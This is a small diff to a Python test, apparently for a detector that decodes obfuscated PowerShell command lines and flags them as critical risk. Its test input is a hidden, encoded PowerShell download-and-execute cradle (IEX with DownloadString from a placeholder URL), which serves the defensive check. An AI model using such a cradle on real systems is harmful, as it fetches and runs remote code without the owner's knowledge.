@@ -18,7 +18,8 @@ def _enc(ps: str) -> str:
 
 
 def test_decodes_encoded_powershell():
-    cmd = f"powershell.exe -nop -w hidden -enc {_enc('IEX (New-Object Net.WebClient).DownloadString(\"http://x\")')}"
+    payload = _enc('IEX (New-Object Net.WebClient).DownloadString("http://x")')
+    cmd = f"powershell.exe -nop -w hidden -enc {payload}"
     r = analyze_command_line(cmd)
     assert "DownloadString" in r["decoded_payload"]
     assert r["risk"] == "critical"
